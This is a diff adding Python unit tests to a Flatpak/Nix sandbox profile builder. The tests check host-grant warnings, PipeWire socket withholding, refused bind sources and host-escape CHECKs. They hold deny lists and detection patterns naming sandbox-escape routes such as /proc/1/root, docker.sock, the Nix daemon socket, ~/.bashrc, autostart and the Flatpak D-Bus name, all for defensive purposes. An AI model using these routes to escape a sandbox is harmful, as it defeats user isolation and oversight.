         self.assertIn(line, "\n".join(_row_lines(r)))
         r["groups"] = [g | {"passthrough": "excluded"}]
         self.assertNotIn("runtime-directory grant", "\n".join(_row_lines(r)))
+
+
+class HostGrants(unittest.TestCase):
+    """build_permissions: grants of host or host-root that survive every
+    layer (`hostGrants`), whichever layer added them, and the report's
+    CHECK for them; writable whole-home grants get a NOTE of their own
+    (security-tradeoffs.md 6.2)."""
+
+    def build(self, filesystems=None, overrides=None):
+        from types import SimpleNamespace
+
+        p, g = DisplayPolicyLayer.plan(self, overrides=overrides)
+        if filesystems is not None:
+            g.res = {"matched": True, "method": "flathub"}
+            entry = {"context": {"filesystems": filesystems}}
+            p.db = SimpleNamespace(entry=lambda _id: entry, arch="x86_64")
+        p.build_permissions(g)
+        return g
+
+    def test_host_grants_any_layer(self):
+        g = self.build(["host", "home:ro"])
+        self.assertEqual(g.host_grants, ["host"])
+        self.assertEqual(g.broad_grants, ["host", "home:ro"])
+        g = self.build(["host:ro"])
+        self.assertEqual(g.host_grants, ["host:ro"])
+        # narrowed away by the user
+        g = self.build(["host"], overrides={"fake": {"permissions": ["--nofilesystem=host"]}})
+        self.assertEqual(g.host_grants, [])
+        # added by the user, read-only included
+        g = self.build(overrides={"fake": {"permissions": ["--filesystem=host-root:ro"]}})
+        self.assertEqual(g.host_grants, ["host-root:ro"])
+        self.assertEqual(g.broad_grants, [])
+        g = self.build(["home", "host-os"])
+        self.assertEqual(g.host_grants, [])
+
+    def lines(self, **g):
+        from flatnix_mkprofile.cli import _row_lines
+
+        g = {"appId": "org.example.Fake", "method": "flathub", "source": "flathub"} | g
+        r = {"package": "fake-1.0", "decision": "wrapped", "reason": None, "groups": [g]}
+        return "\n".join(_row_lines(r))
+
+    def test_report(self):
+        check = (
+            "CHECK: not meaningfully sandboxed: host reaches the raw session bus and the"
+            " compositor, PipeWire and PulseAudio sockets in your runtime directory, even"
+            " read-only"
+        )
+        out = self.lines(broadGrants=["host", "home:ro"], hostGrants=["host"])
+        self.assertIn(check, out)
+        self.assertNotIn("broad Flathub filesystem grant: host", out)
+        # home:ro keeps the plain NOTE
+        self.assertIn("NOTE: broad Flathub filesystem grant: home:ro;", out)
+        out = self.lines(broadGrants=["host:ro"], hostGrants=["host:ro"])
+        self.assertIn("CHECK: not meaningfully sandboxed: host:ro reaches the raw session bus", out)
+        self.assertNotIn("NOTE: broad Flathub", out)
+        # from the user's layer: no broad grant, still the CHECK
+        out = self.lines(hostGrants=["host-root:ro"])
+        self.assertIn("CHECK: not meaningfully sandboxed: host-root:ro reaches", out)
+        # writable home, configuration or data directory: a NOTE that
+        # reads differently from the read-only one
+        out = self.lines(broadGrants=["home", "xdg-config"], hostGrants=[])
+        self.assertIn(
+            "NOTE: write access to your home (home xdg-config): can run code outside the"
+            " sandbox (as under Flatpak)",
+            out,
+        )
+        self.assertNotIn("not meaningfully sandboxed", out)
+        self.assertNotIn("NOTE: broad Flathub filesystem grant", out)
+        out = self.lines(broadGrants=["home:ro"], hostGrants=[])
+        self.assertNotIn("write access", out)
+        self.assertNotIn("CHECK: not meaningfully", out)
+        # an unwrapped group has no sandbox
+        out = self.lines(broadGrants=["host"], hostGrants=["host"], passthrough="excluded")
+        self.assertNotIn("not meaningfully sandboxed", out)
+        # a manifest without hostGrants (an older one): the host grants
+        # among broadGrants still get the CHECK, not silence
+        out = self.lines(broadGrants=["host", "home:ro"])
+        self.assertIn(check, out)
+        self.assertIn("NOTE: broad Flathub filesystem grant: home:ro;", out)
+
+    def test_report_user_added(self):
+        # a host grant the configuration added: one CHECK, not the writable
+        # home and runtime-directory lines as well; the others stay
+        opt = "apps.fake.permissions"
+        out = self.lines(
+            hostGrants=["host"],
+            userHomeGrants=[{"grant": "host", "option": opt}, {"grant": "~/x", "option": opt}],
+            runtimeDirGrants=[
+                {"grant": "host", "option": opt},
+                {"grant": "xdg-run/example:ro", "option": opt},
+            ],
+        )
+        self.assertEqual(out.count("CHECK: not meaningfully sandboxed: host reaches"), 1, out)
+        self.assertIn("CHECK: writable home grant added by apps.fake.permissions (~/x):", out)
+        self.assertIn(
+            "CHECK: runtime-directory grant added by apps.fake.permissions (xdg-run/example:ro):",
+            out,
+        )
+        out = self.lines(
+            hostGrants=["host-root:ro"],
+            runtimeDirGrants=[{"grant": "host-root:ro", "option": opt}],
+        )
+        self.assertIn("CHECK: not meaningfully sandboxed: host-root:ro reaches", out)
+        self.assertNotIn("runtime-directory grant", out)
+        # the fix names both ways: drop the grant you added, or revoke
+        # Flathub's
+        self.assertIn(
+            "remove it from apps.<name>.permissions if you added it there, else add"
+            " --nofilesystem=host-root there",
+            out,
+        )
 
 
 class MultiarchGrants(unittest.TestCase):
@@ -2811,7 +4816,7 @@ class MultiarchGrants(unittest.TestCase):
         return g, layers, perms["context"].get("features") or []
 
     def test_flathub_entry(self):
-        g, layers, feats = self.build(["multiarch"])
+        g, _layers, feats = self.build(["multiarch"])
         self.assertEqual(feats, ["multiarch"])
         self.assertEqual(g.multiarch_from, ["flathub:" + self.APP])
 
@@ -2908,6 +4913,226 @@ class MultiarchGrants(unittest.TestCase):
             out,
         )
         self.assertEqual(out.count("multiarch seccomp filter is on"), 1)
+
+
+class UsernsPipewireLayer(unittest.TestCase):
+    """build_permissions: with apps.<name>.allowUserNamespaces, the
+    nix-userns:pipewire layer withholds the PipeWire sockets that the
+    Flathub and nix-overrides layers grant (docs/apps.md, "Firefox-based
+    browsers"); apps.<name>.permissions can grant them again."""
+
+    FLATHUB = {
+        "arches": ["x86_64", "aarch64"],
+        "context": {
+            "filesystems": ["xdg-download", "xdg-run/pipewire-0:ro"],
+            "sockets": ["pulseaudio", "wayland"],
+        },
+    }
+
+    def build(self, userns, overrides=None, entry=None, nix_ov=None):
+        from types import SimpleNamespace
+
+        p, g = DisplayPolicyLayer.plan(self, overrides=overrides)
+        if entry is not None:
+            g.res = {"matched": True, "method": "flathub"}
+            p.db = SimpleNamespace(entry=lambda _id: entry, arch="x86_64")
+        if nix_ov is not None:
+            p.nix_overrides = {g.app_id: nix_ov}
+        g.userns = userns
+        _source, layers, perms, _env, ctx = p.build_permissions(g)
+        return g, layers, perms["context"], ctx
+
+    def test_flathub_grant_withheld(self):
+        from flatnix_mkprofile.wrap import USERNS_PIPEWIRE_LAYER, Plan
+
+        g, layers, pctx, ctx = self.build(True, entry=self.FLATHUB)
+        # a read-only bind does not stop connect(): withheld as well
+        self.assertEqual(ctx.filesystems["xdg-run/pipewire-0"], C.MODE_NONE)
+        self.assertIn("!xdg-run/pipewire-0", pctx["filesystems"])
+        self.assertNotIn("!xdg-run/pipewire-0-manager", pctx["filesystems"])
+        self.assertEqual(layers, ["flathub:org.example.Fake", USERNS_PIPEWIRE_LAYER])
+        self.assertEqual(g.userns_withheld, ["xdg-run/pipewire-0"])
+        # what stays reachable is listed for the report's CHECK
+        self.assertEqual(
+            Plan.userns_identity_grants({"permissions": {"context": pctx}}),
+            ["pulseaudio", "wayland"],
+        )
+
+    def test_without_user_namespaces_unchanged(self):
+        g, layers, pctx, ctx = self.build(False, entry=self.FLATHUB)
+        self.assertEqual(ctx.filesystems["xdg-run/pipewire-0"], C.MODE_RO)
+        self.assertIn("xdg-run/pipewire-0:ro", pctx["filesystems"])
+        self.assertEqual(layers, ["flathub:org.example.Fake"])
+        self.assertEqual(g.userns_withheld, [])
+
+    def test_no_grant_no_layer(self):
+        # nothing grants a PipeWire socket: the profile stays as it was
+        for entry in (None, {"arches": ["x86_64"], "context": {"sockets": ["pulseaudio"]}}):
+            _g0, layers0, pctx0, _ = self.build(False, entry=entry)
+            g, layers, pctx, _ = self.build(True, entry=entry)
+            self.assertEqual(layers, layers0)
+            self.assertEqual(pctx, pctx0)
+            self.assertEqual(g.userns_withheld, [])
+
+    def test_nix_overrides_and_manager_socket(self):
+        from flatnix_mkprofile.wrap import USERNS_PIPEWIRE_LAYER
+
+        g, layers, pctx, ctx = self.build(
+            True,
+            nix_ov=[
+                "--filesystem=xdg-run/pipewire-0-manager",
+                "--filesystem=xdg-run/pipewire-0:create",
+            ],
+        )
+        self.assertEqual(
+            layers, ["strict", "nix-overrides:org.example.Fake", USERNS_PIPEWIRE_LAYER]
+        )
+        self.assertEqual(g.userns_withheld, ["xdg-run/pipewire-0", "xdg-run/pipewire-0-manager"])
+        for fs in g.userns_withheld:
+            self.assertEqual(ctx.filesystems[fs], C.MODE_NONE)
+            self.assertIn("!" + fs, pctx["filesystems"])
+
+    def test_user_regrant_wins(self):
+        from flatnix_mkprofile.wrap import USERNS_PIPEWIRE_LAYER, Plan
+
+        g, layers, pctx, ctx = self.build(
+            True,
+            entry=self.FLATHUB,
+            overrides={"fake": {"permissions": ["--filesystem=xdg-run/pipewire-0"]}},
+        )
+        # the user's layer merges after the withholding one
+        self.assertEqual(
+            layers,
+            ["flathub:org.example.Fake", USERNS_PIPEWIRE_LAYER, "module:apps.fake"],
+        )
+        self.assertEqual(ctx.filesystems["xdg-run/pipewire-0"], C.MODE_RW)
+        self.assertIn("xdg-run/pipewire-0", pctx["filesystems"])
+        # no NOTE, and the identity CHECK lists the socket again
+        self.assertEqual(g.userns_withheld, [])
+        self.assertEqual(
+            Plan.userns_identity_grants({"permissions": {"context": pctx}}),
+            ["pulseaudio", "wayland", "xdg-run/pipewire-0"],
+        )
+
+    def test_any_pipewire_socket_grant_withheld(self):
+        # generic path patterns: every PipeWire socket in the runtime
+        # directory, as xdg-run/... or /run/user/<uid>/..., in any mode
+        from flatnix_mkprofile.wrap import USERNS_PIPEWIRE_LAYER
+
+        for fs, key in (
+            ("xdg-run/pipewire-0", "xdg-run/pipewire-0"),
+            ("xdg-run/pipewire-0:ro", "xdg-run/pipewire-0"),
+            ("xdg-run/pipewire-0-manager", "xdg-run/pipewire-0-manager"),
+            ("xdg-run/pipewire-0-manager:ro", "xdg-run/pipewire-0-manager"),
+            ("xdg-run/pipewire-1:create", "xdg-run/pipewire-1"),
+            ("/run/user/1000/pipewire-0", "/run/user/1000/pipewire-0"),
+            ("/run/user/1000/pipewire-0-manager:ro", "/run/user/1000/pipewire-0-manager"),
+            ("/var/run/user/1000/pipewire-0", "/var/run/user/1000/pipewire-0"),
+        ):
+            with self.subTest(fs=fs):
+                entry = {"arches": ["x86_64"], "context": {"filesystems": [fs]}}
+                g, layers, pctx, ctx = self.build(True, entry=entry)
+                self.assertEqual(ctx.filesystems[key], C.MODE_NONE)
+                self.assertIn("!" + key, pctx["filesystems"])
+                self.assertEqual(layers, ["flathub:org.example.Fake", USERNS_PIPEWIRE_LAYER])
+                self.assertEqual(g.userns_withheld, [key])
+                self.assertIn(key, [d["value"] for d in g.dropped if d["kind"] == "filesystem"])
+
+    def test_other_runtime_paths_and_pulseaudio_kept(self):
+        # the PulseAudio socket (sound) and other paths stay: no layer
+        keep = [
+            "xdg-run/pulse/native",
+            "xdg-run/pulse:ro",
+            "xdg-run/pipewirex",
+            "xdg-run/speech-dispatcher:ro",
+            "xdg-run/pipewire-0/sub",
+            "/run/user/1000/pulse/native",
+            "/run/udev:ro",
+        ]
+        entry = {
+            "arches": ["x86_64"],
+            "context": {"filesystems": keep, "sockets": ["pulseaudio", "wayland"]},
+        }
+        _g0, layers0, pctx0, _ = self.build(False, entry=entry)
+        g, layers, pctx, _ = self.build(True, entry=entry)
+        self.assertEqual(layers, layers0)
+        self.assertEqual(pctx, pctx0)
+        self.assertIn("pulseaudio", pctx["sockets"])
+        self.assertEqual(g.userns_withheld, [])
+
+    def test_dropped_records_withheld(self):
+        g, _layers, _pctx, _ctx = self.build(True, entry=self.FLATHUB)
+        withheld = [d for d in g.dropped if d["value"] == "xdg-run/pipewire-0"]
+        self.assertEqual(len(withheld), 1)
+        self.assertEqual(withheld[0]["kind"], "filesystem")
+        self.assertIn("allowUserNamespaces", withheld[0]["reason"])
+        # granted back: nothing withheld, nothing recorded
+        g, _layers, _pctx, _ctx = self.build(
+            True,
+            entry=self.FLATHUB,
+            overrides={"fake": {"permissions": ["--filesystem=xdg-run/pipewire-0:ro"]}},
+        )
+        self.assertEqual([d for d in g.dropped if "allowUserNamespaces" in d["reason"]], [])
+
+    def test_layer_after_engine_layers(self):
+        # after the zypak/electron layer, before the apps.<name> ones
+        from types import SimpleNamespace
+
+        from flatnix_mkprofile.wrap import USERNS_PIPEWIRE_LAYER
+
+        p, g = DisplayPolicyLayer.plan(
+            self, overrides={"fake": {"permissions": ["--socket=pulseaudio"]}}
+        )
+        g.res = {"matched": True, "method": "flathub"}
+        p.db = SimpleNamespace(entry=lambda _id: self.FLATHUB, arch="x86_64")
+        g.inner = ("electron", "closure", None, "disabled")
+        g.userns = True
+        _source, layers, _perms, _env, _ctx = p.build_permissions(g)
+        self.assertEqual(
+            layers,
+            [
+                "flathub:org.example.Fake",
+                "nix-electron:closure",
+                USERNS_PIPEWIRE_LAYER,
+                "module:apps.fake",
+            ],
+        )
+
+    def test_passthrough_untouched(self):
+        from types import SimpleNamespace
+
+        p, g = DisplayPolicyLayer.plan(self)
+        g.res = {"matched": True, "method": "flathub"}
+        p.db = SimpleNamespace(entry=lambda _id: self.FLATHUB, arch="x86_64")
+        g.userns = True
+        g.passthrough = "disabled"
+        _source, layers, _perms, _env, ctx = p.build_permissions(g)
+        self.assertEqual(layers, ["flathub:org.example.Fake"])
+        self.assertEqual(ctx.filesystems["xdg-run/pipewire-0"], C.MODE_RO)
+        self.assertEqual(g.userns_withheld, [])
+
+    def test_report_note(self):
+        from flatnix_mkprofile.cli import _row_lines
+
+        def text(**g):
+            r = {
+                "package": "app-1",
+                "decision": "wrapped",
+                "reason": None,
+                "groups": [{"appId": "org.x.A", "method": "flathub", "source": "flathub", **g}],
+            }
+            return "\n".join(_row_lines(r, None))
+
+        note = (
+            "NOTE: direct PipeWire socket withheld because of allowUserNamespaces"
+            " (xdg-run/pipewire-0); re-grant in apps.<name>.permissions"
+        )
+        self.assertIn(
+            note,
+            text(userNamespaces=True, userNamespacesWithheld=["xdg-run/pipewire-0"]),
+        )
+        self.assertNotIn("withheld because", text(userNamespaces=True))
+        self.assertNotIn("withheld because", text(userNamespaces=True, userNamespacesWithheld=[]))
 
 
 class KeyFileAndExec(unittest.TestCase):
@@ -3022,6 +5247,310 @@ class CliWrapper(unittest.TestCase):
         opts = WC.plan(spec, closures)["profile"]["options"]
         self.assertEqual((opts["landlock"], opts["hostTheming"]), ("off", False))
 
+    def test_landlock_per_entry(self):
+        # cli.<name>.landlock (the module resolves null to the global
+        # value): "require" lands in the profile; anything else than
+        # auto/require/off is refused at build time
+        spec, closures = self.full_spec()
+        spec["profileDefaults"]["options"] = {"landlock": "require"}
+        self.assertEqual(WC.plan(spec, closures)["profile"]["options"]["landlock"], "require")
+        spec["profileDefaults"]["options"] = {"landlock": "yes"}
+        with self.assertRaises(W.BuildError):
+            WC.plan(spec, closures)
+
+    def test_bind_source_above_runtime_dir(self):
+        # a bind of the runtime directory or a directory above it (/run,
+        # /run/user, any spelling) shows every host socket there and
+        # flatnix's own state: refused at build time, as the GUI refuses
+        # the same paths as filesystems; /nix likewise (Nix's state, the
+        # daemon socket)
+        for src in (
+            "/run",
+            "/run/user",
+            "/run/user/1000",
+            "/var/run",
+            "/var/run/user",
+            "//run/user",
+            "/run/./user",
+            "/run/user/1000/.flatpak",
+            "/nix",
+            "/nix/",
+        ):
+            spec, closures = self.full_spec(binds=[{"src": src, "dest": "/hostrun"}])
+            with self.assertRaises(W.BuildError, msg=src):
+                WC.plan(spec, closures)
+        for src in ("/run/media", "/srv/run/user", "/runx", "/nix/store", "/nixos"):
+            spec, closures = self.full_spec(binds=[{"src": src, "dest": "/x"}])
+            WC.plan(spec, closures)
+
+    def test_report_checks(self):
+        # the cli report's CHECKs come from the GUI report's generic
+        # classifiers (context.py, Plan.userns_identity_grants), never
+        # from the tool
+        def checks(**kw):
+            cli = {"binds": kw.pop("binds", [])}
+            return WC.report_checks(self.spec(cli=cli, **kw))
+
+        def one(prefix, **kw):
+            got = [c for c in checks(**kw) if c.startswith(prefix)]
+            self.assertEqual(len(got), 1, (prefix, kw, checks(**kw)))
+            return got[0]
+
+        self.assertEqual(checks(), [])
+        self.assertEqual(checks(network=True, permissions=["--socket=wayland"]), [])
+        # read-write binds into the home directory, whatever readOnly says
+        for src in ("~/x", "/home/alice/x", "/root/x"):
+            for extra in ({}, {"readOnly": ["hooks"]}):
+                c = one("CHECK: writable home path", binds=[{"src": src, "mode": "rw", **extra}])
+                self.assertIn(f"bind {src} rw", c)
+                self.assertIn("runs code the tool wrote", c)
+        for b in ({"src": "~/x", "mode": "ro"}, {"src": "/srv/data", "mode": "rw"}):
+            self.assertEqual(checks(binds=[b]), [], b)
+        # a writable home grant in permissions, likewise
+        self.assertIn(
+            "~/.config/foo",
+            one("CHECK: writable home path", permissions=["--filesystem=~/.config/foo"]),
+        )
+        # host-escape grants (context.py ESCAPE_BUS_NAMES, ESCAPE_SOCKETS,
+        # escape_filesystem_reason)
+        for perm, shown in (
+            ("--talk-name=org.freedesktop.Flatpak", "org.freedesktop.Flatpak=talk"),
+            ("--talk-name=org.gnome.Shell.Extensions", "org.gnome.Shell.Extensions=talk"),
+            ("--socket=session-bus", "session-bus"),
+            ("--filesystem=~/.config/autostart", "~/.config/autostart"),
+        ):
+            c = one("CHECK: host-escape grant", permissions=[perm])
+            self.assertIn(shown, c)
+            self.assertIn("outside the sandbox", c)
+        # an escape is not listed again as a writable home path, and is
+        # listed once in the escape line
+        self.assertFalse(
+            any(
+                c.startswith("CHECK: writable home path")
+                for c in checks(permissions=["--filesystem=~/.local/bin"])
+            )
+        )
+        c = one("CHECK: host-escape grant", permissions=["--filesystem=~/.local/bin"])
+        self.assertEqual(c.count("~/.local/bin"), 1, c)
+        c = one(
+            "CHECK: host-escape grant",
+            binds=[{"src": "/run/user/1000/docker.sock", "mode": "ro"}],
+        )
+        self.assertIn("bind /run/user/1000/docker.sock ro", c)
+        # runtime-directory grants, read-only ones too
+        for perm in ("--filesystem=xdg-run/pipewire-0", "--filesystem=/run/user/1000/foo:ro"):
+            c = one("CHECK: runtime-directory grant", permissions=[perm])
+            self.assertIn(perm.split("=", 1)[1], c)
+        self.assertIn(
+            "bind /run/user/1000/foo ro",
+            one("CHECK: runtime-directory grant", binds=[{"src": "/run/user/1000/foo"}]),
+        )
+        # user namespaces with a socket of a service that identifies its
+        # clients by /.flatpak-info (Plan.userns_identity_grants)
+        self.assertEqual(checks(allowUserNamespaces=True), [])
+        self.assertEqual(checks(permissions=["--socket=pulseaudio"]), [])
+        c = one(
+            "CHECK: user namespaces with",
+            allowUserNamespaces=True,
+            permissions=["--socket=pulseaudio", "--socket=wayland"],
+        )
+        self.assertIn("pulseaudio", c)
+        self.assertIn("wayland", c)
+        self.assertIn("/.flatpak-info", c)
+        self.assertIn(
+            "xdg-run/pipewire-0",
+            one(
+                "CHECK: user namespaces with",
+                allowUserNamespaces=True,
+                permissions=["--filesystem=xdg-run/pipewire-0"],
+            ),
+        )
+        # bind sources count for the identity check too
+        self.assertIn(
+            "/run/user/1000/pulse",
+            one(
+                "CHECK: user namespaces with",
+                allowUserNamespaces=True,
+                binds=[{"src": "/run/user/1000/pulse"}],
+            ),
+        )
+        # a read-write bind that is a host escape is not listed again as a
+        # writable home path
+        got = checks(binds=[{"src": "~/.bashrc", "mode": "rw"}])
+        self.assertIn(
+            "bind ~/.bashrc rw",
+            one("CHECK: host-escape grant", binds=[{"src": "~/.bashrc", "mode": "rw"}]),
+        )
+        self.assertFalse(any(c.startswith("CHECK: writable home path") for c in got), got)
+        # absolute spellings of a home directory, in permissions and binds:
+        # the same CHECKs as the ~/ spelling
+        for perm, prefix in (
+            ("--filesystem=/home/me/.config/autostart", "CHECK: host-escape grant"),
+            ("--filesystem=/home/me/.config/systemd/user:create", "CHECK: host-escape grant"),
+            ("--filesystem=/root/.bashrc", "CHECK: host-escape grant"),
+            ("--filesystem=/home/me/x", "CHECK: writable home path"),
+            ("--filesystem=/root//x", "CHECK: writable home path"),
+            ("--filesystem=/home", "CHECK: writable home path"),
+        ):
+            got = checks(permissions=[perm])
+            self.assertEqual(len(got), 1, (perm, got))
+            self.assertTrue(got[0].startswith(prefix), (perm, got))
+        for perm in ("--filesystem=/home/me/x:ro", "--filesystem=/homes/x", "--filesystem=/rootfs"):
+            self.assertEqual(checks(permissions=[perm]), [], perm)
+        got = checks(binds=[{"src": "/home/me/.config/autostart", "mode": "rw"}])
+        self.assertEqual(len(got), 1, got)
+        self.assertTrue(got[0].startswith("CHECK: host-escape grant"), got)
+        with self.assertRaises(W.BuildError):
+            checks(permissions=["--filesystem=xdg-run/.flatpak"])
+
+    def test_report_checks_from_merged_grants(self):
+        # the ssh-agent and "landlock = off with the network" CHECKs follow
+        # the grants the profile gets, from the options or from
+        # `permissions`, and not the options alone
+        def checks(**kw):
+            return WC.report_checks(self.spec(**kw))
+
+        def ssh(**kw):
+            return [c for c in checks(**kw) if c.startswith("CHECK: ssh-agent")]
+
+        def off(**kw):
+            return [
+                c for c in checks(**kw) if c.startswith("CHECK: landlock = off with the network")
+            ]
+
+        self.assertEqual(len(ssh(allowSshAgent=True)), 1)
+        self.assertEqual(len(ssh(permissions=["--socket=ssh-auth"])), 1)
+        self.assertEqual(len(ssh(allowSshAgent=True, permissions=["--socket=ssh-auth"])), 1)
+        self.assertEqual(ssh(allowSshAgent=True, permissions=["--nosocket=ssh-auth"]), [])
+        self.assertEqual(ssh(), [])
+        self.assertIn("sign", ssh(allowSshAgent=True)[0])
+        landlock_off = {"options": {"landlock": "off"}}
+        self.assertEqual(len(off(network=True, **landlock_off)), 1)
+        self.assertEqual(len(off(permissions=["--share=network"], **landlock_off)), 1)
+        self.assertEqual(off(network=True, permissions=["--unshare=network"], **landlock_off), [])
+        self.assertEqual(off(**landlock_off), [])
+        for ll in ("auto", "require"):
+            self.assertEqual(off(network=True, options={"landlock": ll}), [], ll)
+        self.assertEqual(off(network=True), [])
+        self.assertIn("X server", off(network=True, **landlock_off)[0])
+
+    def test_bind_source_refused_like_extra_binds(self):
+        # the extraBinds source rules (common-options.nix sysSecret) apply to
+        # cli binds as well: the raw system bus, systemd's sockets, Flatpak's
+        # state, /proc, Nix's state and the raw X11 sockets, at, under or
+        # above them; the whole home and ~/.var (other sandboxes' data)
+        for src in (
+            "/",
+            "~/",
+            "~/.var",
+            "~/.var/app/org.example.Other",
+            "~/.var/cli/other",
+            "/run/dbus",
+            "/run/dbus/system_bus_socket",
+            "/var/run/dbus",
+            "/run/systemd",
+            "/run/systemd/private",
+            "/run/flatpak",
+            "/proc",
+            "/proc/1/root",
+            "/nix/var",
+            "/nix/var/nix/daemon-socket/socket",
+            "/tmp",
+            "/tmp/.X11-unix",
+            "/tmp/.X11-unix/X0",
+            "//tmp/.X11-unix",
+        ):
+            spec, closures = self.full_spec(binds=[{"src": src, "dest": "/x"}])
+            with self.assertRaises(W.BuildError, msg=src):
+                WC.plan(spec, closures)
+        for src in ("/tmp/work", "/srv/proc", "/nix/store", "~/.varx", "~/x", "/run/media"):
+            spec, closures = self.full_spec(binds=[{"src": src, "dest": "/x"}])
+            WC.plan(spec, closures)
+        # a bind without a source is a build error, not a crash
+        spec, closures = self.full_spec(binds=[{"dest": "/x"}])
+        with self.assertRaises(W.BuildError):
+            WC.plan(spec, closures)
+
+    def test_cli_report(self):
+        # flatnix-mkprofile cli-report: the eval-time grants of each entry,
+        # then its CHECKs, in report.txt and report.json
+        entries = [
+            {
+                "name": "a",
+                "appId": "org.flatnix.cli.a",
+                "package": "a-1",
+                "grants": ["network", "home ~/.var/cli/a"],
+                "spec": {"name": "a", "permissions": ["--talk-name=org.freedesktop.Flatpak"]},
+            },
+            {
+                "name": "b",
+                "appId": "org.flatnix.cli.b",
+                "package": "(shell only)",
+                "grants": ["home ~/.var/cli/b"],
+                "spec": {"name": "b", "cli": {"binds": [{"src": "~/x", "mode": "rw"}]}},
+            },
+            {
+                "name": "c",
+                "appId": "org.flatnix.cli.c",
+                "package": "c-1",
+                "grants": ["home ~/.var/cli/c"],
+                "spec": {"name": "c"},
+            },
+        ]
+        txt, js = WC.cli_report(entries)
+        lines = txt.splitlines()
+        self.assertEqual(len(lines), 3)
+        self.assertTrue(
+            lines[0].startswith(
+                "org.flatnix.cli.a  a-1  network, home ~/.var/cli/a, CHECK: host-escape"
+            ),
+            lines[0],
+        )
+        self.assertIn("CHECK: writable home path", lines[1])
+        self.assertEqual(lines[2], "org.flatnix.cli.c  c-1  home ~/.var/cli/c")
+        self.assertEqual(js["schemaVersion"], 1)
+        self.assertEqual(
+            [(e["name"], e["appId"], e["package"]) for e in js["cli"]],
+            [
+                ("a", "org.flatnix.cli.a", "a-1"),
+                ("b", "org.flatnix.cli.b", "(shell only)"),
+                ("c", "org.flatnix.cli.c", "c-1"),
+            ],
+        )
+        self.assertEqual(js["cli"][2]["grants"], ["home ~/.var/cli/c"])
+        self.assertTrue(js["cli"][0]["grants"][2].startswith("CHECK: host-escape"))
+        # the builder: $out/report.{txt,json} and the `txt` output
+        from flatnix_mkprofile import cli as M
+
+        with tempfile.TemporaryDirectory() as d:
+            attrs = os.path.join(d, "attrs.json")
+            outs = {"out": os.path.join(d, "out"), "txt": os.path.join(d, "report.txt")}
+            with open(attrs, "w") as f:
+                json.dump({"flatnix": {"entries": entries}, "outputs": outs}, f)
+            with mock.patch.dict(os.environ, {"NIX_ATTRS_JSON_FILE": attrs}):
+                self.assertEqual(M.main(["cli-report"]), 0)
+            with open(os.path.join(outs["out"], "report.txt")) as f:
+                self.assertEqual(f.read(), txt)
+            with open(outs["txt"]) as f:
+                self.assertEqual(f.read(), txt)
+            with open(os.path.join(outs["out"], "report.json")) as f:
+                self.assertEqual(json.load(f), js)
+
+    def test_io_uring(self):
+        # docs/security-tradeoffs.md 1.5: options.ioUring from the module
+        # (global or the entry's value); absent for "allow"
+        opts = WC.plan(*self.full_spec())["profile"]["options"]
+        self.assertNotIn("ioUring", opts)
+        for val, want in (("allow", None), ("deny", "deny")):
+            spec, closures = self.full_spec()
+            spec["profileDefaults"]["options"] = {"ioUring": val}
+            opts = WC.plan(spec, closures)["profile"]["options"]
+            self.assertEqual(opts.get("ioUring"), want, val)
+        spec, closures = self.full_spec()
+        spec["profileDefaults"]["options"] = {"ioUring": "off"}
+        with self.assertRaises(W.BuildError):
+            WC.plan(spec, closures)
+
     def test_project_options_are_generic(self):
         # no per-tool knowledge (docs/cli-sandbox.md 2): no tool's
         # configuration files or layout in the builder (no git
@@ -3079,6 +5608,142 @@ class CliWrapper(unittest.TestCase):
                 WC.plan(*self.full_spec(binds=[dict(b, readOnly=[bad])]))
         with self.assertRaises(W.BuildError):
             WC.plan(*self.full_spec(binds=[dict(b, mode="ro", readOnly=["hooks"])]))
+
+
+class NixDaemonTrust(unittest.TestCase):
+    """allowNixDaemon (docs/cli-sandbox.md 5.9): the launcher starts an
+    untrusted proxy (`nix daemon --force-untrusted`) when the entry's Nix
+    passes the build-time probe; `nixDaemonTrust = "inherit"` or a Nix
+    without the feature keep the direct socket."""
+
+    NIX = "/nix/store/" + "1" * 32 + "-nix-2.35.6/bin/nix"
+
+    @staticmethod
+    def reply(minor=38, version=b"2.35.6", trust=2):
+        import struct
+
+        out = struct.pack("<QQ", 0x6478696F, (1 << 8) | minor)
+        if minor >= 33:
+            out += struct.pack("<Q", len(version)) + version + b"\0" * (-len(version) % 8)
+        if minor >= 35:
+            out += struct.pack("<Q", trust)
+        return out + struct.pack("<Q", 0x616C7473)
+
+    def plan_cli(self, probe_result=True, **cli):
+        calls = []
+
+        def probe(nix):
+            calls.append(nix)
+            return probe_result, "probe said so"
+
+        spec, graph = CliWrapper().full_spec(**cli)
+        res = WC.plan(spec, graph, nix_probe=probe)
+        return res["profile"]["cli"], calls
+
+    def test_proxy_when_the_probe_passes(self):
+        cli, calls = self.plan_cli(True, allowNixDaemon=True, nixDaemonNix=self.NIX)
+        self.assertEqual(calls, [self.NIX])
+        self.assertEqual(cli["nixDaemonTrust"], "untrusted")
+        self.assertEqual(cli["nixDaemonProxy"], self.NIX)
+
+    def test_direct_socket_when_the_probe_fails(self):
+        cli, calls = self.plan_cli(False, allowNixDaemon=True, nixDaemonNix=self.NIX)
+        self.assertEqual(calls, [self.NIX])
+        self.assertEqual(cli["nixDaemonTrust"], "untrusted")
+        self.assertNotIn("nixDaemonProxy", cli)
+
+    def test_inherit_and_no_daemon_never_probe(self):
+        cli, calls = self.plan_cli(
+            True, allowNixDaemon=True, nixDaemonNix=self.NIX, nixDaemonTrust="inherit"
+        )
+        self.assertEqual((calls, cli["nixDaemonTrust"]), ([], "inherit"))
+        self.assertNotIn("nixDaemonProxy", cli)
+        cli, calls = self.plan_cli(True, nixDaemonNix=self.NIX)
+        self.assertEqual(calls, [])
+        self.assertNotIn("nixDaemonProxy", cli)
+        self.assertNotIn("nixDaemonTrust", cli)
+        # without a Nix package (lib.wrapCli without nixPackage)
+        out = io.StringIO()
+        with contextlib.redirect_stdout(out):
+            cli, calls = self.plan_cli(True, allowNixDaemon=True)
+        self.assertEqual(calls, [])
+        self.assertNotIn("nixDaemonProxy", cli)
+        # the build log says why the sandbox gets the direct socket
+        self.assertIn("no Nix package", out.getvalue())
+        self.assertIn("daemon socket directly", out.getvalue())
+        with self.assertRaises(W.BuildError):
+            self.plan_cli(True, allowNixDaemon=True, nixDaemonTrust="trusted")
+
+    def test_parse_hello(self):
+        self.assertEqual(WC.parse_hello(self.reply(trust=2)), ("2.35.6", 2))
+        self.assertEqual(WC.parse_hello(self.reply(trust=1)), ("2.35.6", 1))
+        self.assertEqual(WC.parse_hello(self.reply(minor=34)), ("2.35.6", 0))
